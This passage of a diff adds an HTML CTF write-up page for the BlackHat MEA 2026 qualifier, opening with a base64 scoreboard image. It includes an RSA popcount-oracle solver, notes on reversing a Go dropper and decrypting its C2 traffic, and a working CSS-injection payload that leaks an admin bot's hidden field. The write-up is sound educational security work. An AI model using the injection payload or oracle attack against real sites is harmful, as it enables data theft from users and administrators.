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hqj5IDIMao+SGqPkgMgxqj5Iao+SAyDGqPkhqj5IDIMao+SGqPkgMgxqj5Iao+SAyDGqPkhqj5IDIMao+SGqPkgMgxqj5Iao+SAyDGqPkhqj5IDIMao+SGqPkgMgxqj5Iao+SAyDGqPkhqj5IDIMao+SGqPkgMgxqj5Iao+SAyDGqPkhqj5IDIMao+SGqPkgMgxqj5Iao+SAyDGqPkhqj5IDIMao+SGqPkgMgxqj5Iao+SAyDGqPkhqj5IDIMao+SGqPkgMgxqj5Iao+SAhuPt/oRm9Zpy7GhAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAH//2Q==" alt="Scoreboard showing team NONAME101 with 600 points, rank #554, and all six challenges (Dead Drop, free-agentic-tool, Popcnt Oracle, DeckForge, Whisper, Qfact) claimed at 100 points each.">
+      <figcaption>Team NONAME101 &middot; BlackHat MEA Qualification CTF 2026 &middot; scoreboard at time of writing</figcaption>
+    </figure>
+  </header>
+
+  <nav class="index">
+    <a href="#popcnt">01 &middot; Popcnt Oracle &mdash; Crypto</a>
+    <a href="#agentic">02 &middot; free-agentic-tool &mdash; Reversing</a>
+    <a href="#deaddrop">03 &middot; Dead Drop &mdash; Web</a>
+    <a href="#qfact">04 &middot; Qfact &mdash; Forensics</a>
+    <a href="#whisper">05 &middot; Whisper &mdash; Forensics</a>
+    <a href="#deckforge">06 &middot; DeckForge &mdash; Web</a>
+  </nav>
+
+  <!-- ================= POPCNT ORACLE ================= -->
+  <section class="case" id="popcnt">
+    <div class="case-meta"><span class="cat">Crypto</span><span class="dot"></span><span>RSA &middot; side-channel oracle</span></div>
+    <h2 class="entry-title">Popcnt Oracle</h2>
+
+    <div class="summary">
+      <p>The service generates a fresh 2048-bit RSA keypair, encrypts a random message <code>m</code> as <code>c = m^e mod n</code>, then answers unlimited queries of the form <code>x &rarr; popcount(x^d mod n)</code> &mdash; the Hamming weight of the decryption, nothing else. Recovering <code>m</code> exactly and sending it back is the win condition.</p>
+      <p>The oracle looks harmless: it never returns the decrypted value, only how many of its bits are set. But RSA is multiplicatively homomorphic &mdash; querying <code>x = c&middot;a^e mod n</code> decrypts to <code>a&middot;m mod n</code> for any multiplier <code>a</code> we choose. That turns a single popcount leak into a programmable probe over every scaled copy of the secret.</p>
+    </div>
+
+    <h3 class="sub">Attack</h3>
+    <ol class="steps">
+      <li><b>Doubling chain.</b> Let <code>y_i = 2^i&middot;m mod n</code>. Query two parallel channels per step: <code>w_i = popcount(y_i)</code> and <code>w'_i = popcount(n &minus; y_i)</code>.</li>
+      <li><b>Read the exact signal.</b> A left-shift never changes a number's popcount &mdash; only reduction mod <code>n</code> can. So: no wrap &rArr; <code>y_{i+1} = 2y_i</code>, <code>w</code> stays <em>exactly</em> equal. A wrap &rArr; <code>n &minus; y_{i+1} = 2(n-y_i)</code> exactly, so <code>w'</code> stays equal instead. A change in <code>w</code> proves bit&nbsp;1 of <code>m/n</code>'s binary expansion; a change in <code>w'</code> proves bit&nbsp;0.</li>
+      <li><b>Handle the rare collision.</b> Both channels occasionally stay flat by coincidence (&asymp;1.2% of steps, ~25 of 2100+ bits). For those, sweep odd multipliers <code>a = 3, 5, 7&hellip;</code> and apply the same two-channel trick to <code>frac(a&middot;y_i/n)</code> &mdash; each measurement rules out one of the two remaining bit hypotheses until only one survives.</li>
+      <li><b>Reassemble and verify.</b> With every bit known, <code>m = floor(n&middot;B / 2^K)</code> (checked &plusmn;1) is confirmed against <code>pow(m, e, n) == c</code> and sent back on the same connection &mdash; keys are per-connection, so the recovery has to happen live.</li>
+    </ol>
+
+    <h3 class="sub">Core of the exploit</h3>
+    <pre><code><span class="tok-c"># w_i = popcount(y_i), y_i = 2^i * m mod n</span>
+<span class="tok-c"># doubling: no wrap => w unchanged (exact); wrap => w' unchanged (exact)</span>
+pow2e = pow(2, e, n)
+xs = []
+for i in range(K + 1):
+    xs.append(c * P[i] % n)         <span class="tok-c"># decrypts to  y_i</span>
+    xs.append(c * (n - P[i]) % n)   <span class="tok-c"># decrypts to -y_i = n - y_i</span>
+
+bits = [None] * (K + 1)
+for i in range(K):
+    if w[i+1] != w[i]:
+        bits[i+1] = 1
+    elif wc[i+1] != wc[i]:
+        bits[i+1] = 0
+    <span class="tok-c"># else: resolve with odd-multiplier grid intersection</span></code></pre>
+
+    <div class="flagbox">
+      <span class="lbl">Flag</span>
+      <code>BHFlagY&#123;c993988a8f439982a9fb43f8eb2c9221&#125;</code>
+    </div>
+    <p class="note">Full solver: <code>Crypto/popcnt_oracle/solve_remote.py</code>. Verified against a local instance before submission (recovers <code>m</code> exactly, then confirms via <code>pow(m,e,n)==c</code>).</p>
+  </section>
+
+  <!-- ================= FREE-AGENTIC-TOOL ================= -->
+  <section class="case" id="agentic">
+    <div class="case-meta"><span class="cat">Reversing</span><span class="dot"></span><span>Go dropper &middot; gRPC C2 &middot; traffic decryption</span></div>
+    <h2 class="entry-title">free-agentic-tool</h2>
+
+    <div class="summary">
+      <p><code>free-agent.exe</code> is a stripped Go&nbsp;1.20.5 Windows dropper. Its <code>.data</code> section hides a 7&nbsp;MB blob tagged <code>FALZ</code> &mdash; a custom two-layer codec (bit-flag LZ77, then an XOR/SUB stream cipher keyed from 32 bytes at a fixed VA). At package init, a patched <code>archive/zip.initDeflate</code> decompresses that blob into a <em>second</em> PE32+: the real payload, a garble-obfuscated gRPC AI-agent client.</p>
+      <p>The agent talks to its controller in plaintext HTTP/2 (h2c), but every message body is wrapped in AES-256-GCM. The session key comes from an X25519 exchange whose "random" private key is anything but:</p>
+    </div>
+
+    <pre><code>priv    = SHA256(username + "_" + hostname)   <span class="tok-c"># not random</span>
+shared  = X25519(priv, server_pub)
+h3      = SHA256(nonce16)                     <span class="tok-c"># from the Init response</span>
+h1      = SHA256(shared)
+session = SHA256(h3 || h1)</code></pre>
+
+    <h3 class="sub">Steps</h3>
+    <ol class="steps">
+      <li><b>Deobfuscate the dropper.</b> Locate the <code>FALZ</code> blob (10-byte header, big-endian payload length), reverse the LZ77 flag/token stream, then undo <code>out[i] = (in[i] ^ key[(7i+3)%32]) - key[i%32]</code> to recover a valid embedded PE.</li>
+      <li><b>Recover the X25519 key.</b> <code>username</code>/<code>hostname</code> are visible in decrypted diagnostics and the gRPC identity string (<code>agent@DESKTOP-DD6SS6U</code>), so the "random" private key is just a SHA-256 away.</li>
+      <li><b>Derive the session key.</b> Replay the captured <code>Init</code> response against the dropped agent under Wine, breakpoint the three <code>crypto/sha256</code> calls, and confirm <code>key = SHA256(h3 || h1)</code>.</li>
+      <li><b>Decrypt the capture.</b> Parse h2c DATA frames from <code>traffic.pcapng</code>, split length-prefixed gRPC messages, decrypt each <code>(12-byte nonce, ct||tag)</code> field with the recovered key.</li>
+      <li><b>Follow the C2 session.</b> <code>whoami</code> &rarr; <code>dir</code> &rarr; read <code>key.txt</code> &rarr; OpenSSL AES-256-CBC encrypt <code>flag.txt</code> &rarr; exfiltrate <code>flag.txt.enc</code>. Decrypt it locally with the recovered key and PBKDF2-SHA256 (200,000 iterations) to read the flag.</li>
+    </ol>
+
+    <div class="flagbox">
+      <span class="lbl">Flag</span>
+      <code>BHFlagY&#123;wh4t_y0u_5Ee_15n't_wh4t_y0u_G3t_8cc56ad688964fd5f72f3c414971b1d6&#125;</code>
+    </div>
+    <p class="note">Full solver: <code>Rev/free-agentic-tool/dist/dist/solve.py</code>.</p>
+  </section>
+
+  <!-- ================= DEAD DROP ================= -->
+  <section class="case" id="deaddrop">
+    <div class="case-meta"><span class="cat">Web</span><span class="dot"></span><span>CSS injection &middot; admin-bot exfiltration</span></div>
+    <h2 class="entry-title">Dead Drop</h2>
+
+    <div class="summary">
+      <p><em>Poste Restante</em> is a paste board: submit a title, body, and an optional <code>css</code> field; a <code>/report</code> endpoint sends the post's URL to an admin bot that renders it. No script execution is possible &mdash; the app strips tags &mdash; but the <code>css</code> field is spliced directly into a <code>&lt;style&gt;</code> block, and that alone is enough. Modern CSS3 <code>:has()</code> selectors can branch on attribute values, and a matched selector can trigger a network request &mdash; which the admin bot obligingly issues.</p>
+      <p>The result is a blind, character-at-a-time oracle against whatever hidden value the bot's page holds (here, the flag sitting in a form field the bot can see but we can't): make one CSS rule per candidate character, each pointing a different tracking pixel at the bot; whichever pixel fires in the view log names the correct character.</p>
+    </div>
+
+    <h3 class="sub">Steps</h3>
+    <ol class="steps">
+      <li><b>Break out of the injection point.</b> Close the app's own <code>&lt;style&gt;</code> tag and open a new one from inside the <code>css</code> field: <code>/* &lt;/style&gt;&lt;style&gt;...&lt;/style&gt;&lt;style&gt; */</code> &mdash; the comment syntax keeps the surrounding CSS parser happy on both sides of the break.</li>
+      <li><b>Build one selector per candidate character.</b> For a known prefix and each character <code>c</code> in the charset, emit a rule that matches only when the hidden field's value starts with <code>prefix + c</code>, and set a distinct beacon URL as its <code>background-image</code>:
+        <pre><code>body:has(*[value^="{prefix}{c}"]:not([name="id"]))
+  { background-image: url(/px/{id}?c={index}) }</code></pre>
+      </li>
+      <li><b>Report the post and read the beacon log.</b> <code>POST /report</code> sends the bot to render the page (and load whichever pixel matched); <code>GET /post/&lt;id&gt;/views</code> returns the fired beacons as JSON. Whichever index shows up is the next character &mdash; append it and repeat.</li>
+      <li><b>Confirm completion.</b> Periodically test an exact-match selector (<code>value="{prefix}"</code>, no trailing wildcard) to detect when the extracted string is already the full value, rather than a prefix of something longer.</li>
+    </ol>
+
+    <h3 class="sub">Extraction loop</h3>
+    <pre><code>def test_chars(prefix, charset):
+    nid = <span class="tok-c"># id of the pixel post we're about to create</span>
+    rules = []
+    for i, ch in enumerate(charset):
+        val = esc(prefix) + esc(ch)
+        rules.append(f'body:has(*[value^="{val}"]:not([name="id"]))'
+                      f'{{background-image:url(/px/{nid}?c={i})}}')
+    payload = f'/* &lt;/style&gt;&lt;style&gt;{"".join(rules)}&lt;/style&gt;&lt;style&gt; */ x{{color:red}}'
+    <span class="tok-c"># POST /post with css=payload, POST /report, then GET /post/&lt;id&gt;/views</span>
+    <span class="tok-c"># -> whichever ?c= index appears in the beacon log is the next character</span></code></pre>
+
+    <div class="flagbox">
+      <span class="lbl">Flag</span>
+      <code>BHFlagY&#123;516f895cf5b251350ef56d6dfbd2001e&#125;</code>
+    </div>
+    <p class="note">Extraction script: <code>Web/dead-drop/extract6.py</code>, run against a Flagyard-hosted instance across several sessions (the bot and connection dropped repeatedly under load, hence the retry/resume scripts alongside it) until the closing brace confirmed a complete flag.</p>
+  </section>
+
+  <!-- ================= QFACT ================= -->
+  <section class="case" id="qfact">
+    <div class="case-meta"><span class="cat">Forensics</span><span class="dot"></span><span>Windows triage &middot; ransomware &middot; Defender quarantine recovery</span></div>
+    <h2 class="entry-title">Qfact</h2>
+
+    <div class="summary">
+      <p>The evidence package is a Windows triage image from a host (<code>DESKTOP-KLPAT9O</code>, user <code>jmartin</code>) hit by a ransomware note (<code>READ_ME.txt</code>) claiming AES-256 encryption of the Documents folder. But the "attack" is a training-grade HTA dropper, not real ransomware &mdash; the encryption key and IV recipe are both derivable from artifacts still sitting on disk, and one of the encrypted files carries the flag.</p>
+      <p>The twist is that the dropper itself never survived on disk in the clear &mdash; Windows Defender caught and quarantined it. Defender's quarantine store isn't opaque, though: it's RC4-encrypted with a key hardcoded in <code>mpengine.dll</code> and reused across every install, a fact documented since 2021. Pulling the dropper back out of quarantine is what exposes the encryption logic.</p>
+    </div>
+
+    <h3 class="sub">Steps</h3>
+    <ol class="steps">
+      <li><b>Recover the dropper from Defender quarantine.</b> Parse <code>ProgramData/Microsoft/Windows Defender/Quarantine/Entries/{guid}</code> and its paired <code>ResourceData</code> blob, both RC4-encrypted with Defender's well-known static key (documented quarantine-format layout). Decrypting recovers <code>Q3_Financial_Review.hta</code> in full.</li>
